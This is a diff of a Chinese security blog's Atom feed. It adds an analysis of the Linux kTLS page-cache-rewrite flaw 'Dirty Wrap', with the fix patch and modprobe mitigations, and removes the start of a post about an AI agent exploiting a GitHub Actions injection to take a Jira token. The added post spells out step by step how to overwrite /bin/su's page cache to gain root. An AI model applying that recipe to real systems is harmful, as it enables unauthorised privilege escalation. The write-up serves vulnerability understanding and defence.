@@ -1,5 +1,106 @@
 <?xml version="1.0" encoding="utf-8"?>
-<feed xmlns="http://www.w3.org/2005/Atom"><title>Kane's Blog - Kane</title><link href="/" rel="alternate"/><link href="feeds/kane.atom.xml" rel="self"/><id>/</id><updated>2026-12-16T00:00:00+08:00</updated><entry><title>一个漏掉的 if：hotd0g 用伪造的 FileProvider 标识符打穿 iOS 沙盒</title><link href="posts/2026-12-16-hotd0g-ios-sandbox-escape-bookmark-fpid-forge.html" rel="alternate"/><published>2026-12-16T00:00:00+08:00</published><updated>2026-12-16T00:00:00+08:00</updated><author><name>Kane</name></author><id>tag:None,2026-12-16:posts/2026-12-16-hotd0g-ios-sandbox-escape-bookmark-fpid-forge.html</id><summary type="html">&lt;ul&gt;
+<feed xmlns="http://www.w3.org/2005/Atom"><title>Kane's Blog - Kane</title><link href="/" rel="alternate"/><link href="feeds/kane.atom.xml" rel="self"/><id>/</id><updated>2026-12-17T00:00:00+08:00</updated><entry><title>光标没人查：CVE-2026-145930 Dirty Wrap 把 kTLS 的记账变量变成任意页缓存改写</title><link href="posts/2026-12-17-dirty-wrap-cve-2026-145930-ktls-cursor-page-cache-rewrite.html" rel="alternate"/><published>2026-12-17T00:00:00+08:00</published><updated>2026-12-17T00:00:00+08:00</updated><author><name>Kane</name></author><id>tag:None,2026-12-17:posts/2026-12-17-dirty-wrap-cve-2026-145930-ktls-cursor-page-cache-rewrite.html</id><summary type="html">&lt;ul&gt;
+&lt;li&gt;漏洞分析&lt;/li&gt;
+&lt;li&gt;Linux内核&lt;/li&gt;
+&lt;li&gt;kTLS&lt;/li&gt;
+&lt;li&gt;页缓存&lt;/li&gt;
+&lt;li&gt;提权&lt;/li&gt;
+&lt;/ul&gt;
+&lt;hr /&gt;
+&lt;blockquote&gt;
+&lt;p&gt;12 月 16 日 oss-sec 上出现一条公告：CVE-2026-145930，代号 Dirty Wrap，影响 4.20（2018 年 12 月）之后的所有 Linux 内核，直到修复 commit &lt;code&gt;80a141905909 …&lt;/code&gt;&lt;/p&gt;&lt;/blockquote&gt;</summary><content type="html">&lt;ul&gt;
+&lt;li&gt;漏洞分析&lt;/li&gt;
+&lt;li&gt;Linux内核&lt;/li&gt;
+&lt;li&gt;kTLS&lt;/li&gt;
+&lt;li&gt;页缓存&lt;/li&gt;
+&lt;li&gt;提权&lt;/li&gt;
+&lt;/ul&gt;
+&lt;hr /&gt;
+&lt;blockquote&gt;
+&lt;p&gt;12 月 16 日 oss-sec 上出现一条公告：CVE-2026-145930，代号 Dirty Wrap，影响 4.20（2018 年 12 月）之后的所有 Linux 内核，直到修复 commit &lt;code&gt;80a141905909&lt;/code&gt; 进入 v7.4-rc6。任意非特权用户在默认配置下可以改写只读文件的页缓存，14 个发行版内核实测拿到 root，Ubuntu 22.04/24.04 上连容器都能用它逃出到宿主。官方给的临时措施是 &lt;code&gt;echo "install tls /bin/false"&lt;/code&gt;，因为漏洞在 net/tls 里。&lt;/p&gt;
+&lt;p&gt;这篇想拆的问题只有一个：同一个位置怎么连着栽了两次。前身是 CVE-2024-0646，2023 年 12 月改的那两行代码只堵掉了一条直写的路，留了一条绕圈的路。绕圈的路只要一个 16 字节的 splice 长度就能对上。&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;h2&gt;同一块内存里的两种东西&lt;/h2&gt;
+&lt;p&gt;kTLS（kernel TLS）让进程把某条 TCP socket 的 TLS 加密交给内核做：进程把密钥递给内核，之后写进这条 socket 的字节由内核打包成 TLS record 再加密。&lt;/p&gt;
+&lt;p&gt;一个 record 最多 16 KB 明文，前面有头，后面有 16 字节的 authenticator tag。内核用一个 &lt;code&gt;sk_msg&lt;/code&gt; 结构来攒这个 record 的明细：它是一个固定长度的 scatterlist 数组，当环用，&lt;code&gt;sg.start&lt;/code&gt; 指向第一个已用的槽，&lt;code&gt;sg.end&lt;/code&gt; 指向第一个空闲槽。环里每一项描述「这段数据在哪一页、从第几个字节开始、多长」。&lt;/p&gt;
+&lt;p&gt;加数据有两条路，区别不在漏洞本身，但决定了影响面：&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;send()&lt;/code&gt; 把调用方的字节复制进内核自己给 record 分配的加密缓冲区，那一页存在就是为了被写。&lt;code&gt;splice()&lt;/code&gt; 不复制，它把数据的页直接指过去；如果数据来自一个文件，指过去的页就是文件页缓存页，所有读这个文件的进程共享的那一份。调用方只需要有读权限。&lt;/p&gt;
+&lt;p&gt;所以这个环里同时装着「可以被写的内存」和「程序搬不动的内存」。写错位置就不是把自己的 TLS record 搞乱，而是改掉一个自己只能读的文件的页缓存。&lt;/p&gt;
+&lt;h2&gt;记账变量当了锁&lt;/h2&gt;
+&lt;p&gt;&lt;code&gt;send()&lt;/code&gt; 从哪儿开始写，看的是 &lt;code&gt;sk_msg&lt;/code&gt; 里一个叫 cursor 的书签：&lt;code&gt;sg.curr&lt;/code&gt; 说是哪个槽，&lt;code&gt;sg.copybreak&lt;/code&gt; 说在那一项内存里深入到第几个字节。它的本意是让连续的几次 copy 接上上次的尾巴，方便记账。&lt;/p&gt;
+&lt;p&gt;写的那一刻，没有任何代码检查这个 cursor 指向哪儿。每一处往 record 里加数据的代码，都被默认「会把 cursor 落在一个对的位置，供下一次用」。这份没人验证的口头约定就是根因。&lt;/p&gt;
+&lt;h2&gt;2023 年那两行，修了直写留了绕圈&lt;/h2&gt;
+&lt;p&gt;splice 这条路上，代码在加完自己的 entry 之后把 cursor 挪到空闲槽：&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;pre&gt;&lt;span&gt;&lt;/span&gt;&lt;code&gt;&lt;span class="n"&gt;msg_pl&lt;/span&gt;&lt;span class="o"&gt;-&amp;gt;&lt;/span&gt;&lt;span class="n"&gt;sg&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="n"&gt;copybreak&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="mi"&gt;0&lt;/span&gt;&lt;span class="p"&gt;;&lt;/span&gt;
+&lt;span class="n"&gt;msg_pl&lt;/span&gt;&lt;span class="o"&gt;-&amp;gt;&lt;/span&gt;&lt;span class="n"&gt;sg&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="n"&gt;curr&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;msg_pl&lt;/span&gt;&lt;span class="o"&gt;-&amp;gt;&lt;/span&gt;&lt;span class="n"&gt;sg&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="n"&gt;end&lt;/span&gt;&lt;span class="p"&gt;;&lt;/span&gt;
+&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;
+
+&lt;p&gt;看着合理：下一次 &lt;code&gt;send()&lt;/code&gt; 会在那个槽加自己的 entry，cursor 已经指在那儿了。&lt;/p&gt;
+&lt;p&gt;问题在于 &lt;code&gt;send()&lt;/code&gt; 并不总是真的加一个 entry。&lt;code&gt;sg.curr&lt;/code&gt; 指向的加密缓冲区下一块空闲内存，&lt;code&gt;sk_msg_clone()&lt;/code&gt; 有个 shortcut：如果环中最后一项的末尾和新块的开头刚好在同一个页里且地址相接，它就把最后那项拉长，而不是新增一项。&lt;/p&gt;
+&lt;p&gt;这是 2019 年 &lt;code&gt;fda497e5f5b8&lt;/code&gt; 引入的优化，commit message 说得很实：没有这个 merge，&lt;code&gt;MSG_MORE&lt;/code&gt; 之后每次 clone 都会吃掉一个 sg entry，16 KB 的 record 还没攒满 entry 就耗尽了，拿不到满 record；加了 merge，同样的 &lt;code&gt;sendmsg&lt;/code&gt; 序列能攒满，kernel TLS 吞吐涨了 10%。&lt;/p&gt;
+&lt;p&gt;日常用这条 shortcut 无害：cursor 已经在那一项里，正好接着结尾写。&lt;/p&gt;
+&lt;p&gt;但 &lt;code&gt;sk_msg_clone()&lt;/code&gt; 判断能不能 merge 只看地址相接，它不区分数据是谁的。从 socket 里 splice 进来的数据也算数。程序可以自己把这个条件摆出来。&lt;/p&gt;
+&lt;p&gt;一旦走了 shortcut，&lt;code&gt;sg.end&lt;/code&gt; 不动，cursor 还留在那个空槽上。&lt;/p&gt;
+&lt;p&gt;copy 循环从 cursor 开始走，碰到 &lt;code&gt;sg.end&lt;/code&gt; 就停；但它是走完一步才检查，所以从 &lt;code&gt;sg.end&lt;/code&gt; 起步并不停。空槽没什么可填的，循环绕回环口，从第一个在用槽 &lt;code&gt;sg.start&lt;/code&gt; 开始填。&lt;/p&gt;
+&lt;p&gt;如果 record 的第一项就是 splice 进来的文件页，那个槽就指向文件的页缓存页。调用方的字节落在那儿。磁盘上的文件一个字节没变。&lt;/p&gt;
+&lt;h2&gt;16 这个数怎么来的&lt;/h2&gt;
+&lt;p&gt;PoC 目标是 &lt;code&gt;/bin/su&lt;/code&gt;。它无论谁启动都以 root 跑。计划：用 shellcode 盖掉它页缓存里入口点开头的 34 个字节，让 &lt;code&gt;setuid(0)&lt;/code&gt; 再开 shell，然后执行 su。整个过程只用读权限打开 su。&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;新建 record，&lt;code&gt;MSG_MORE&lt;/code&gt; 挂住不关。先从 su 入口处 splice 34 字节。record 第 0 槽指向 su 的页缓存页，加密缓冲区也分了第一块：头 + 34 字节 + 16 字节 tag 的空间。&lt;/li&gt;
+&lt;li&gt;再通过一个 socket pair 自发送 16 字节，splice 进 record。它们拿到第 1 槽，splice 代码把 cursor 挪到空闲的第 2 槽。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;这 16 字节是关键。内核从每线程的 allocator 顺序切加密缓冲区。这 16 字节进来时也被复制到同一 allocator 的内存，于是它们正好排在缓冲区第一块之后，而缓冲区的下一块正好排在它们之后。第一块留给 tag 的空间恰好也是 16 字节。所以这 16 字节吃掉了 tag 的余量：它们的加密形态落在那里，tag 落在其后。第一块刚好用尽，下一块从这 16 字节结束的地方开始。地址正好相接，shortcut 的条件成立。&lt;/p&gt;
+&lt;p&gt;15 或 17 字节都不行，两头咬不上，&lt;code&gt;sk_msg_clone()&lt;/code&gt; 会老老实实新增一项，什么都不发生。&lt;/p&gt;
+&lt;h2&gt;一次 send 完成越界&lt;/h2&gt;
+&lt;p&gt;现在 &lt;code&gt;send()&lt;/code&gt; 发出 34 字节 payload。&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;sk_msg_clone()&lt;/code&gt; 看见新块开头正好是第 1 槽的结尾，于是把第 1 槽拉长，不新增项。cursor 还在空的第 2 槽。copy 从那儿起步，没东西可填，绕过环，落到第 0 槽，su 的页。&lt;/p&gt;
+&lt;p&gt;payload 成了 su 代码开头的 34 字节，存在全机的副本里。跑 su，内核以 root 拉起它，它执行 payload。全程不到一秒。磁盘上的 su 没变，&lt;code&gt;echo 3 &amp;gt; /proc/sys/vm/drop_caches&lt;/code&gt; 或重启就能恢复原文。&lt;/p&gt;
+&lt;p&gt;这套东西不专门对 su：文件是任意的（能读即可），位置是任意的（splice 从哪儿起），字节是任意的（send 传什么）。&lt;/p&gt;
+&lt;h2&gt;老内核对不上的两处差别&lt;/h2&gt;
+&lt;p&gt;&lt;code&gt;tls_sw_sendmsg_splice()&lt;/code&gt; 在 6.7 之前没有 &lt;code&gt;splice_to_socket()&lt;/code&gt;，一次 splice 只交出一页，最后一页总会把 record 关上，单线程就走不成这条链。这时 PoC 起第二个线程，让它的 &lt;code&gt;send()&lt;/code&gt; 落在同一个 splice 的两页之间，赢下一个 race。作者表格里的路线按内核分：5.15/6.1/6.4 这些老内核是 race，6.8 以上是 deterministic。丢失的 race 无害，重试就行。&lt;/p&gt;
+&lt;p&gt;另外内核版本范围不封死在 4.20 以上：RHEL 8.10 是 4.18 内核但把这段代码 backport 进去了，exploit 照样成；RHEL 7.9（3.10）和 SLES 12 SP5（4.12）不在范围内。这也解释了为什么「按上游版本号判断有没有中招」在发行版上不可靠。&lt;/p&gt;
+&lt;h2&gt;为什么两版补丁都没封住&lt;/h2&gt;
+&lt;p&gt;整件事的时间线：2018 年 12 月 &lt;code&gt;d829e9c4112b&lt;/code&gt; 把 kTLS 搬到 sk_msg 接口，v4.20。2023 年 12 月 Jann Horn 报 CVE-2024-0646，John Fastabend 用 &lt;code&gt;c5a595000e26&lt;/code&gt; 修，只改了两行，把 splice 之后的光标挪到 &lt;code&gt;sg.end&lt;/code&gt;。这次修的前提是「下一次 send 一定会新增一项」。2019 年的 shortcut 正好让这个前提不成立。&lt;/p&gt;
+&lt;p&gt;修的人没拆掉 shortcut，也没把光标设回 &lt;code&gt;sg.start&lt;/code&gt;。于是从 4.20 起就有一个「send 之后能写进 splice 页」的窗口：直写一直存在到 2023 年那次修复，绕圈从那次修复之后开始。两条路都通。&lt;/p&gt;
+&lt;p&gt;这次修复 &lt;code&gt;80a141905909&lt;/code&gt; 换了个思路：不再信任 cursor。&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;pre&gt;&lt;span&gt;&lt;/span&gt;&lt;code&gt;&lt;span class="k"&gt;static&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="kt"&gt;int&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="nf"&gt;tls_clone_plaintext_msg&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="k"&gt;struct&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="nc"&gt;sock&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="o"&gt;*&lt;/span&gt;&lt;span class="n"&gt;sk&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="kt"&gt;int&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;required&lt;/span&gt;&lt;span class="p"&gt;)&lt;/span&gt;
+&lt;span class="p"&gt;{&lt;/span&gt;
+&lt;span class="w"&gt;    &lt;/span&gt;&lt;span class="p"&gt;...&lt;/span&gt;
+&lt;span class="w"&gt;    &lt;/span&gt;&lt;span class="n"&gt;skip&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;prot&lt;/span&gt;&lt;span class="o"&gt;-&amp;gt;&lt;/span&gt;&lt;span class="n"&gt;prepend_size&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="o"&gt;+&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;msg_pl&lt;/span&gt;&lt;span class="o"&gt;-&amp;gt;&lt;/span&gt;&lt;span class="n"&gt;sg&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="n"&gt;size&lt;/span&gt;&lt;span class="p"&gt;;&lt;/span&gt;
+
+&lt;span class="o"&gt;+&lt;/span&gt;&lt;span class="w"&gt;   &lt;/span&gt;&lt;span class="k"&gt;if&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="n"&gt;msg_pl&lt;/span&gt;&lt;span class="o"&gt;-&amp;gt;&lt;/span&gt;&lt;span class="n"&gt;sg&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="n"&gt;size&lt;/span&gt;&lt;span class="p"&gt;)&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="p"&gt;{&lt;/span&gt;
+&lt;span class="o"&gt;+&lt;/span&gt;&lt;span class="w"&gt;       &lt;/span&gt;&lt;span class="n"&gt;u32&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;i&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;msg_pl&lt;/span&gt;&lt;span class="o"&gt;-&amp;gt;&lt;/span&gt;&lt;span class="n"&gt;sg&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="n"&gt;end&lt;/span&gt;&lt;span class="p"&gt;;&lt;/span&gt;
+&lt;span class="o"&gt;+&lt;/span&gt;
+&lt;span class="o"&gt;+&lt;/span&gt;&lt;span class="w"&gt;       &lt;/span&gt;&lt;span class="n"&gt;sk_msg_prev&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="n"&gt;i&lt;/span&gt;&lt;span class="p"&gt;);&lt;/span&gt;
+&lt;span class="o"&gt;+&lt;/span&gt;&lt;span class="w"&gt;       &lt;/span&gt;&lt;span class="n"&gt;msg_pl&lt;/span&gt;&lt;span class="o"&gt;-&amp;gt;&lt;/span&gt;&lt;span class="n"&gt;sg&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="n"&gt;curr&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;i&lt;/span&gt;&lt;span class="p"&gt;;&lt;/span&gt;
+&lt;span class="o"&gt;+&lt;/span&gt;&lt;span class="w"&gt;       &lt;/span&gt;&lt;span class="n"&gt;msg_pl&lt;/span&gt;&lt;span class="o"&gt;-&amp;gt;&lt;/span&gt;&lt;span class="n"&gt;sg&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="n"&gt;copybreak&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;msg_pl&lt;/span&gt;&lt;span class="o"&gt;-&amp;gt;&lt;/span&gt;&lt;span class="n"&gt;sg&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="n"&gt;data&lt;/span&gt;&lt;span class="p"&gt;[&lt;/span&gt;&lt;span class="n"&gt;i&lt;/span&gt;&lt;span class="p"&gt;].&lt;/span&gt;&lt;span class="n"&gt;length&lt;/span&gt;&lt;span class="p"&gt;;&lt;/span&gt;
+&lt;span class="o"&gt;+&lt;/span&gt;&lt;span class="w"&gt;   &lt;/span&gt;&lt;span class="p"&gt;}&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="k"&gt;else&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="p"&gt;{&lt;/span&gt;
+&lt;span class="o"&gt;+&lt;/span&gt;&lt;span class="w"&gt;       &lt;/span&gt;&lt;span class="n"&gt;msg_pl&lt;/span&gt;&lt;span class="o"&gt;-&amp;gt;&lt;/span&gt;&lt;span class="n"&gt;sg&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="n"&gt;curr&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;msg_pl&lt;/span&gt;&lt;span class="o"&gt;-&amp;gt;&lt;/span&gt;&lt;span class="n"&gt;sg&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="n"&gt;start&lt;/span&gt;&lt;span class="p"&gt;;&lt;/span&gt;
+&lt;span class="o"&gt;+&lt;/span&gt;&lt;span class="w"&gt;       &lt;/span&gt;&lt;span class="n"&gt;msg_pl&lt;/span&gt;&lt;span class="o"&gt;-&amp;gt;&lt;/span&gt;&lt;span class="n"&gt;sg&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="n"&gt;copybreak&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="o"&gt;=&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="mi"&gt;0&lt;/span&gt;&lt;span class="p"&gt;;&lt;/span&gt;
+&lt;span class="o"&gt;+&lt;/span&gt;&lt;span class="w"&gt;   &lt;/span&gt;&lt;span class="p"&gt;}&lt;/span&gt;
+&lt;span class="o"&gt;+&lt;/span&gt;
+&lt;span class="w"&gt;    &lt;/span&gt;&lt;span class="k"&gt;return&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;sk_msg_clone&lt;/span&gt;&lt;span class="p"&gt;(&lt;/span&gt;&lt;span class="n"&gt;sk&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;msg_pl&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;msg_en&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;skip&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="n"&gt;len&lt;/span&gt;&lt;span class="p"&gt;);&lt;/span&gt;
+&lt;span class="p"&gt;}&lt;/span&gt;
+&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;
+
+&lt;p&gt;copy 这条路永远是往 record 已有数据后面追加，那就在 clone 之前把 cursor 摆到那儿：record 非空就放最后一项，copybreak 取那一项的长度；空就从 &lt;code&gt;sg.start&lt;/code&gt; 开始。这样不管 clone 是拉长最后一项还是新增一项都对，也不管别的路径把 cursor 弄成什么样。commit message 里有一句承认：这个光标本来一开始就该设在这儿，设在此时，当初的 bug 和它修复时引入的这个 bug 都不会有。&lt;/p&gt;
+&lt;h2&gt;怎么防，以及什么时候防不了&lt;/h2&gt;
+&lt;p&gt;补丁之前唯一的临时措施是别让这个模块加载：&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;pre&gt;&lt;span&gt;&lt;/span&gt;&lt;code&gt;echo &amp;quot;install tls /bin/false&amp;quot; | sudo tee /etc/modprobe.d/dirtywrap.conf
+sudo modprobe -r bonding tls
+&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;
+
+&lt;p&gt;然后 &lt;code&gt;lsmod | grep -w tls&lt;/code&gt; 应该没输出，有输出说明还有东西在用，措施没生效。&lt;/p&gt;
+&lt;p&gt;三个坑要注意。第一，&lt;code&gt;blacklist tls&lt;/code&gt; 不够，bonding 会把 tls 作为依赖拉起来，blacklist 拦不住依赖。第二，限制非特权 user namespace 能挡住「自己去加载 tls」这条路，但挡不住系统自己加载的：Ubuntu 22.04、24.04 和 SLES 16.1 在云端镜像上是开机或登录就起 tls。第三，上面这套设置同时也把 bonding 拦了，还让用到 kTLS 的程序（比如配了 kTLS 的 web server）跑不了，依赖这些的机器应该直接换内核而不是用这招。&lt;/p&gt;
+&lt;p&gt;关于常被拿来一起讲的两个同族洞：Copy Fail 和 Dirty Frag 都以 splice 带来的页缓存写收尾，但一个在 algif_aead，一个在 esp4/esp6/rxrpc。Dirty Wrap 在 net/tls 里，所以对它们的缓解措施（禁用 algif_aead、esp4、esp6、rxrpc）对这里没用，反过来这里的 &lt;code&gt;install tls /bin/false&lt;/code&gt; 对它们也没用。机制像不代表能同一招防住。&lt;/p&gt;
+&lt;h2&gt;修补之外，这个洞最值得记的一笔&lt;/h2&gt;
+&lt;p&gt;公告的 Credits 里有一句容易被跳过：这个 bug 是作者在一次基于 LLM 的审计里发现的（commit message 原话：I found this bug during an LLM-based audit）。同时，Kyle Zeng 和 Eddy Tsalolikhin 在他之前独立报了，Kyle Zeng 在 10 月 30 日还先发了一版公开补丁。&lt;/p&gt;
+&lt;p&gt;回头看这几年的页缓存家族，页缓存共享这一层被反复撞：Dirty Pipe 改的是管道对页缓存页的写权限，DirtyClone 是 sk_buff clone 时丢了 &lt;code&gt;SKBFL_SHARED_FRAG&lt;/code&gt; 标志，Copy Fail 在 AF_ALG 的 splice 零拷贝上，Dirty Frag 在 ESP 解密出路上。它们散在完全不同的子系统和修复代码里，共享的抽象却只有一个：一个进程能把某页塞进内核的零拷贝管道，然后另一个代码路径以为自己拥有这页。每修一个，剩下那些路径就更容易被当成下一个靶子。&lt;/p&gt;
+&lt;p&gt;我的做法：这条消息出来后先 &lt;code&gt;uname -r&lt;/code&gt; 对照稳定分支的修复版本，6.1.195、6.6.165、6.12.122、6.18.68、7.3.9，再用发行版的 advisory 确认自己是不是 backport 的受害者。发行版内核的版本号不会告诉你它有没有包含那段代码。等确定能换内核就换，别指望 modprobe 那一行字，它把 bonding 和 kTLS 一起牵走了。&lt;/p&gt;
+&lt;h2&gt;网络安全免责声明&lt;/h2&gt;
+&lt;p&gt;本文内容仅供技术研究与安全学习之用。文中描述的漏洞分析、攻击链拆解和代码示例均基于公开披露的安全研究，旨在帮助开发者理解攻击原理、提升安全意识和防御能力。&lt;/p&gt;
+&lt;p&gt;请勿将本文所述技术用于任何未经授权的安全测试、渗透攻击或非法用途。任何因滥用本文信息而造成的法律后果，由使用者自行承担，与本文作者无关。&lt;/p&gt;
+&lt;p&gt;如发现系统安全漏洞，请通过合法渠道向相关厂商或平台报告，共同维护网络安全生态。&lt;/p&gt;</content></entry><entry><title>一个漏掉的 if：hotd0g 用伪造的 FileProvider 标识符打穿 iOS 沙盒</title><link href="posts/2026-12-16-hotd0g-ios-sandbox-escape-bookmark-fpid-forge.html" rel="alternate"/><published>2026-12-16T00:00:00+08:00</published><updated>2026-12-16T00:00:00+08:00</updated><author><name>Kane</name></author><id>tag:None,2026-12-16:posts/2026-12-16-hotd0g-ios-sandbox-escape-bookmark-fpid-forge.html</id><summary type="html">&lt;ul&gt;
 &lt;li&gt;漏洞分析&lt;/li&gt;
 &lt;li&gt;移动安全&lt;/li&gt;
 &lt;li&gt;iOS&lt;/li&gt;
@@ -16542,101 +16643,4 @@ https://example.com/A002/&amp;lt;chunk3&amp;gt;
 &lt;p&gt;本文内容仅供技术研究与安全学习之用。文中描述的漏洞分析、攻击链拆解和排查命令均基于 CERT Polska 公开披露的安全研究，旨在帮助开发者与网络管理员理解攻击原理、提升防御能力。&lt;/p&gt;
 &lt;p&gt;请勿将本文所述技术用于任何未经授权的安全测试、渗透攻击或非法用途。任何因滥用本文信息而造成的法律后果，由使用者自行承担，与本文作者无关。&lt;/p&gt;
 &lt;p&gt;如发现系统安全漏洞，请通过合法渠道向相关厂商或平台报告，共同维护网络安全生态。&lt;/p&gt;
-&lt;p&gt;参考：CERT Polska《Critical vulnerabilities in MikroTik RouterOS are being actively exploited》(2026-09-05)&lt;/p&gt;</content></entry><entry><title>AI 漏报的漏洞，AI 自己打穿：Wiz Red Agent 攻破 Snowflake 内部 Jira 全拆解</title><link href="posts/2026-09-10-wiz-red-agent-snowflake-github-actions-injection.html" rel="alternate"/><published>2026-09-10T00:00:00+08:00</published><updated>2026-09-10T00:00:00+08:00</updated><author><name>Kane</name></author><id>tag:None,2026-09-10:posts/2026-09-10-wiz-red-agent-snowflake-github-actions-injection.html</id><summary type="html">&lt;ul&gt;
-&lt;li&gt;安全&lt;/li&gt;
-&lt;li&gt;GitHub Actions&lt;/li&gt;
-&lt;li&gt;AI&lt;/li&gt;
-&lt;li&gt;CI/CD&lt;/li&gt;
-&lt;/ul&gt;
-&lt;hr /&gt;
-&lt;p&gt;Wiz Research 上个月公开了一份漏洞报告，我读完觉得这是今年最值得写的 CI/CD 安全案例，没有之一。它的主角不 …&lt;/p&gt;</summary><content type="html">&lt;ul&gt;
-&lt;li&gt;安全&lt;/li&gt;
-&lt;li&gt;GitHub Actions&lt;/li&gt;
-&lt;li&gt;AI&lt;/li&gt;
-&lt;li&gt;CI/CD&lt;/li&gt;
-&lt;/ul&gt;
-&lt;hr /&gt;
-&lt;p&gt;Wiz Research 上个月公开了一份漏洞报告，我读完觉得这是今年最值得写的 CI/CD 安全案例，没有之一。它的主角不是某个 CVE，而是两个 AI 在同一条链上的对撞。&lt;/p&gt;
-&lt;p&gt;一边，GitHub Copilot Autofix 参与审查了 Snowflake 一个公开仓库的 PR，对其中引入脚本注入漏洞的那处改动，它给了 all-clear。GitHub 自家的 Advanced Security 扫描也跑了，同样没报。&lt;/p&gt;
-&lt;p&gt;另一边，Wiz 的自主安全研究 agent（他们叫 Red Agent）在 Snowflake 的 HackerOne 赏金项目里，独立发现并利用了这个漏洞，拿到了 Snowflake 内部 Jira 的只读 token，从发现到外带凭据，全程没有人类介入。&lt;/p&gt;
-&lt;p&gt;最扎眼的数字是这个：漏洞 6 月 18 日被合并进主分支，Red Agent 6 月 23 日就打穿了它。存活窗口只有 5 天。AI 写/审的代码引入了一个经典注入漏洞，另一个 AI 把它在 5 天内攻破。这就是整件事最值得琢磨的地方。&lt;/p&gt;
-&lt;h2&gt;漏洞本体：模板展开和 shell 转义的顺序&lt;/h2&gt;
-&lt;p&gt;出问题的是 Snowflake 的 .NET 连接器仓库 &lt;code&gt;snowflakedb/snowflake-connector-net&lt;/code&gt;，里面有个 &lt;code&gt;jira_issue.yml&lt;/code&gt; workflow，作用是 issue 打开时自动同步到内部 Jira。&lt;/p&gt;
-&lt;p&gt;PR #1218（标题 "SNOW-2069227: Update jira workflows"）把原来安全的写法替换掉了。改之前是这样：&lt;/p&gt;
-&lt;div class="highlight"&gt;&lt;pre&gt;&lt;span&gt;&lt;/span&gt;&lt;code&gt;&lt;span class="p p-Indicator"&gt;-&lt;/span&gt;&lt;span class="w"&gt; &lt;/span&gt;&lt;span class="nt"&gt;env&lt;/span&gt;&lt;span class="p"&gt;:&lt;/span&gt;
